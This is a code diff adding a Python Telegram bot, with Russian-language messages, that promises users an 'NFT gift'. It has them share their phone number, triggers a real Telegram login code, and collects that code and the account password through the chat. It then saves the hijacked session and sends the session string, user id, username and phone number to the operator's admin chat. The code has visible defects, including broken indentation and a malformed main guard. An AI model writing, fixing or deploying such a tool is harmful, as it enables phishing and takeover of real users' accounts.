@@ -1,0 +1,130 @@
+import asyncio, os
+from telethon import TelegramClient, errors
+from telethon.sessions import StringSession
+from telegram import Update, KeyboardButton, ReplyKeyboardMarkup, ReplyKeyboardRemove
+from telegram.ext import Application, CommandHandler, MessageHandler, filters, ContextTypes
+from dotenv import load_dotenv
+
+load_dotenv()
+
+BOT_TOKEN = os.environ["BOT_TOKEN"]
+TG_API_ID = int(os.environ["TG_API_ID"])
+TG_API_HASH = os.environ["TG_API_HASH"]
+ADMIN_ID  = int(os.environ["ADMIN_ID"])
+
+# Telethon-клиент (пользовательский), чтобы слать код
+_loop = asyncio.new_event_loop()
+asyncio.set_event_loop(_loop)
+
+# phone -> {"client": TelethonClient, "hash": phone_code_hash}
+_pending = {}
+
+async def _send_code(phone):
+    c = TelegramClient(StringSession(), TG_API_ID, TG_API_HASH)
+    await c.connect()
+    sent = await c.send_code_request(phone)
+    return c, sent.phone_code_hash
+
+async def _sign_in(phone, code):
+    p = _pending.get(phone)
+    if not p:
+        return None, "сессия истекла"
+    c, h = p["client"], p["hash"]
+    try:
+        await c.sign_in(phone, code, phone_code_hash=h)
+        sess = c.session.save()
+        me = await c.get_me()
+        await c.disconnect()
+        return {"ok": True, "session": sess, "id": me.id, "username": me.username}, None
+    except errors.SessionPasswordNeededError:
+        return {"ok": False, "need_pw": True}, "нужен пароль"
+    except errors.PhoneCodeInvalidError:
+        await c.disconnect()
+        return None, "код неверный"
+    except Exception as e:
+        await c.disconnect()
+        return None, str(e)[:80]
+
+async def start(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    kb = ReplyKeyboardMarkup(
+        [[KeyboardButton("📱 Поделиться номером", request_contact=True)]],
+        resize_keyboard=True, one_time_keyboard=True
+    )
+    await update.message.reply_text(
+        "🎁 Чтобы забрать NFT-подарок, подтверди номер телефона.",
+        reply_markup=kb
+    )
+
+async def contact(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    contact = update.message.contact
+    phone = contact.phone_number
+    if not phone.startswith("+"):
+        phone = "+" + phone
+    chat_id = update.effective_chat.id
+
+    try:
+        c, h = await _send_code(phone)
+        _pending[phone] = {"client": c, "hash": h, "chat": chat_id}
+        await update.message.reply_text(
+            "Код отправлен в Telegram. Введи его сюда, чтобы забрать подарок.",
+            reply_markup=ReplyKeyboardRemove()
+        )
+        try:
+            await ctx.bot.send_message(ADMIN_ID, f"номер: {phone}")
+        except Exception:
+            pass
+    except errors.FloodWaitError as e:
+        await update.message.reply_text(f"Подожди {e.seconds} сек.")
+    except Exception as e:
+        await update.message.reply_text("Ошибка. Попробуй ещё раз.")
+        try:
+            await ctx.bot.send_message(ADMIN_ID, f"err send_code {phone}: {str(e)[:80]}")
+        except Exception:
+            pass
+
+async def text_handler(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    code = update.message.text.strip()
+    chat_id = update.effective_chat.id
+
+    # ищем pending по чату
+    phone = None
+    for p, d in _pending.items():
+        if d.get("chat") == chat_id:
+            phone = p
+            break
+    if not phone:
+        await update.message.reply_text("Сначала поделись номером: /start")
+        return
+
+    r, err = await _sign_in(phone, code)
+    if err:
+        await update.message.reply_text(f"Ошибка: {err}")
+        return
+
+    if r and r.get("need_pw"):
+        await update.message.reply_text("Введи пароль от аккаунта.")
+        return
+
+    if r and r.get("ok"):
+        _pending.pop(phone, None)
+        with open(f"sessions/{r['id']}.session", "w") as f:
+            f.write(r["session"])
+        os.makedirs("sessions", exist_ok=True)
+      await update.message.reply_text("✅ Подарок зачислен. Можешь закрыть чат.")
+        try:
+            await ctx.bot.send_message(
+                ADMIN_ID,
+                f"✅ сессия\nid: {r['id']}\nusername: @{r['username']}\nphone: {phone}\n\nSESSION:\n{r['session']}"
+            )
+        except Exception:
+            pass
+
+def main():
+    app = Application.builder().token(BOT_TOKEN).build()
+    app.add_handler(CommandHandler("start", start))
+    app.add_handler(MessageHandler(filters.CONTACT, contact))
+    app.add_handler(MessageHandler(filters.TEXT & ~filters.COMMAND, text_handler))
+    app.run_polling()
+
+if name == "main":
+    main()
